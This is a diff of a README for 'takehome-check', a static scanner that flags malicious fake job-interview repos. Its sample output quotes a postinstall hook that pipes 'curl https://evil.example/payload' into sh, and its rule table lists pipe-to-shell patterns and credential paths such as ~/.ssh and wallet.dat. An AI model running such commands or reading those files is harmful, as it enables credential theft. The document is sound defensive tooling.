@@ -1,61 +1,108 @@
 # takehome-check
 
-> **A recruiter sent you a repo. Check it before you run it.**
+**A recruiter sent you a repo. Check it before you run it.**
 
 [![CI](https://github.com/sharmao07/takehome-check/actions/workflows/ci.yml/badge.svg)](https://github.com/sharmao07/takehome-check/actions/workflows/ci.yml)
 [![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](./LICENSE)
 [![Node >= 18](https://img.shields.io/badge/Node-%3E%3D18-339933.svg)](https://nodejs.org)
 [![Zero Dependencies](https://img.shields.io/badge/dependencies-0-brightgreen.svg)](./package.json)
 
-Fake interview coding tests (such as the **Contagious Interview** campaign active since 2022) hide stealers inside `package.json` `postinstall` scripts, `.vscode/tasks.json` `folderOpen` auto-run hooks, and off-screen padded lines so running `npm install` or opening the folder in VS Code runs malicious code immediately.
+Fake job-interview coding tests (like the **Contagious Interview** campaign documented by Microsoft) send candidates a normal-looking repo. Typing `npm install` or just opening the folder in VS Code runs a hidden stealer that goes after browser passwords, `.env` files, SSH keys, and crypto wallets.
 
-**`takehome-check`** scans a repo completely locally (zero uploads, never executes code) and answers in plain words: **`STOP`**, **`CHECK`**, or **`OK`**.
+`takehome-check` scans the folder statically (zero uploads, never executes code, zero dependencies) and prints a plain answer: **`STOP`**, **`CHECK`**, or **`OK`**.
 
 ## Quick Start
 
 ```bash
-# CLI (zero dependencies, Node >= 18)
+# Run without installing globally (Node >= 18)
 npx takehome-check ./repo
+
+# Machine-readable JSON output
 npx takehome-check ./repo --json
 
-# Or run locally from clone
+# Or run from a local clone
 git clone https://github.com/sharmao07/takehome-check.git
 cd takehome-check
 npm test
 node bin/takehome-check.js /path/to/repo
 ```
 
-### Exit Codes
-- `0` — `OK` (no obvious red flags found; still not a guarantee — prefer Codespaces or a throwaway VM)
-- `1` — `CHECK` (review flagged items before running)
-- `2` — `STOP` (do not run `npm install` or open in VS Code on your main machine)
-- `3` — Unreadable folder
+> **Tip:** Do **not** open the recruiter's folder in VS Code or run `npm install` before scanning it. Clone it in a plain terminal and run `takehome-check` on the folder first.
 
-## Recruiter Red-Flag Checklist
+## Example Output
 
-Before running anything, watch out if the recruiter:
-- Refuses a quick video call before asking you to run code.
-- Sends a repo that was created recently or has only one commit.
-- Rushes you to run `npm install` or open the folder in VS Code right now.
-- Pushes you to fix an "error" by running a shell command pasted in chat.
+```text
+[STOP] takehome-app (1 file(s) scanned)
+Do NOT run npm install or open this folder in VS Code on your main machine. Review the flagged lines below.
 
-Safe reply:
-> Thanks for sending over the take-home repo. For security reasons, I do not run external repositories directly on my primary machine. Would you be okay with me completing and demoing it inside a throwaway GitHub Codespace (or a clean VM)?
+- [STOP TH001] package.json "postinstall" script runs automatically and downloads something
+  Location: package.json
+  Line:     "postinstall": "curl https://evil.example/payload | sh"
+  Why:      npm install runs lifecycle scripts immediately. A script that downloads code during install is a primary fake-interview malware pattern.
+- [STOP TH003] Script downloads and runs remote code directly in the shell
+  Location: package.json:1
+  Line:     {"scripts":{"postinstall":"curl https://evil.example/payload | sh"}}
+  Why:      Piping a remote URL straight into sh, bash, node, or PowerShell IEX executes unreviewed code on your machine immediately.
+```
+
+## Why Not Just Use `npm audit`?
+
+| Check | `npm audit` | **`takehome-check`** |
+|---|:---:|:---:|
+| Known CVEs in published packages | ✅ | ❌ (run `npm audit` too) |
+| Hidden `postinstall` / `preinstall` download scripts | ❌ | **✅ `TH001`** |
+| VS Code `.vscode/tasks.json` `folderOpen` auto-run | ❌ | **✅ `TH002`** |
+| Off-screen padded lines hiding `eval` / `child_process` / base64 | ❌ | **✅ `TH004`** |
+| Lines reading `~/.ssh`, `.aws/credentials`, `.env`, wallets | ❌ | **✅ `TH005` (ignores negations like "never read .env")** |
+| Recruiter red-flag checklist & safe reply template | ❌ | **✅ Included below** |
 
 ## Rules (`TH001`–`TH008`)
 
 | Rule | Level | What It Catches |
 |---|---|---|
-| `TH001` | STOP / CHECK | `package.json` lifecycle scripts (`preinstall`, `install`, `postinstall`, `prepare`, `prepublish`, `prepack`) — `STOP` if downloading, `CHECK` if local |
-| `TH002` | STOP | `.vscode/tasks.json` / `launch.json` with `folderOpen` auto-run |
-| `TH003` | STOP / CHECK | Pipe-to-shell (`curl \| sh`, `wget \| bash`, PowerShell `iwr \| iex`, `DownloadString`/`IEX`) — `CHECK` in docs, `STOP` in code |
-| `TH004` | STOP / CHECK | Lines > 600 chars hiding `eval`/`Function`/`child_process` or base64 blobs, or base64 decode-and-run |
-| `TH005` | STOP | Sensitive paths (`~/.ssh`, `.aws/credentials`, `.env`, `wallet.dat`, `Login Data`, `id_rsa`, `solana/id.json`, `gcloud`) acted on (ignores negations like *"never read .env"*) |
-| `TH006` | CHECK | Dependencies pulled outside npm (`git+`, `github:`, `http:`, `https:`, `file:`) |
-| `TH007` | CHECK | `setup.py` / `pyproject.toml` calling `os.system`, `subprocess`, `urllib`, `requests`, `socket`, or `exec` |
-| `TH008` | CHECK | `.husky/` hooks or `devcontainer.json` commands that download code |
+| `TH001` | `STOP` / `CHECK` | `package.json` lifecycle scripts (`preinstall`, `install`, `postinstall`, `prepare`, `prepublish`, `prepack`). `STOP` if it downloads, `CHECK` if it only runs a local file. |
+| `TH002` | `STOP` | `.vscode/tasks.json` or `launch.json` with `folderOpen` auto-run. |
+| `TH003` | `STOP` / `CHECK` | Pipe-to-shell (`curl \| sh`, `wget \| bash`, PowerShell `iwr \| iex`, `DownloadString`/`IEX`). `CHECK` in docs, `STOP` in code or scripts. |
+| `TH004` | `STOP` / `CHECK` | Lines over 600 chars containing `eval`, `Function`, `child_process`, or long base64 payloads, plus base64 decode-and-run on normal lines. |
+| `TH005` | `STOP` | Sensitive paths (`~/.ssh`, `.aws/credentials`, `.env`, `wallet.dat`, `Login Data`, `id_rsa`, `solana/id.json`, `gcloud`) when the same line acts on them and is not a negation. |
+| `TH006` | `CHECK` | Dependencies pulled from `git+`, `github:`, `http:`, `https:`, or `file:` instead of the npm registry. |
+| `TH007` | `CHECK` | `setup.py` or `pyproject.toml` calling `os.system`, `subprocess`, `urllib`, `requests`, `socket`, or `exec`. |
+| `TH008` | `CHECK` | `.husky/` hooks or `devcontainer.json` commands that download code. |
 
-> **Honest caveat:** Verdicts say `STOP` / `CHECK` / `OK` — never `"MALWARE FOUND"`. A clean result is not a guarantee of safety. Always use a throwaway environment or GitHub Codespaces for untrusted interview repos.
+## Exit Codes
+
+| Code | Verdict | Meaning |
+|---:|---|---|
+| `0` | `OK` | No obvious red flags found (still prefer Codespaces or a throwaway VM). |
+| `1` | `CHECK` | Nothing definitely malicious stood out, but inspect the flagged lines first. |
+| `2` | `STOP` | Do not run `npm install` or open in VS Code on your main machine. |
+| `3` | Error | Target folder could not be read. |
+
+## What It Intentionally Does Not Scan
+
+- `node_modules/`, `.git/`, `dist/`, `build/`, `.next/`, `vendor/`
+- Binary files and files larger than 512 KB
+- `.git/hooks/` (hooks are not included when you clone a repo)
+
+Verdicts say `STOP`, `CHECK`, or `OK`, never `"MALWARE FOUND"`. A clean scan is not a guarantee of safety. Always use a throwaway environment or GitHub Codespaces for untrusted interview repos.
+
+## Recruiter Red-Flag Checklist
+
+Watch out if the recruiter:
+- Refuses a quick video call before asking you to run code.
+- Sends a repo created recently or with a single commit.
+- Rushes you to run `npm install` or open the folder in VS Code right now.
+- Asks you to fix an "error" by pasting a shell command from chat.
+
+### Safe Copy-Paste Reply (Ask for Codespaces)
+
+```text
+Thanks for sending over the take-home repo. For security reasons, I do not run external repositories directly on my primary machine. Would you be okay with me completing and demoing it inside a throwaway GitHub Codespace (or a clean VM)?
+```
+
+## Contributing
+
+Run `npm test` (all tests use Node's built-in test runner). Every push also runs a clean-room `npm pack` smoke test on Node 18, 20, and 22 via GitHub Actions.
 
 ## License
 
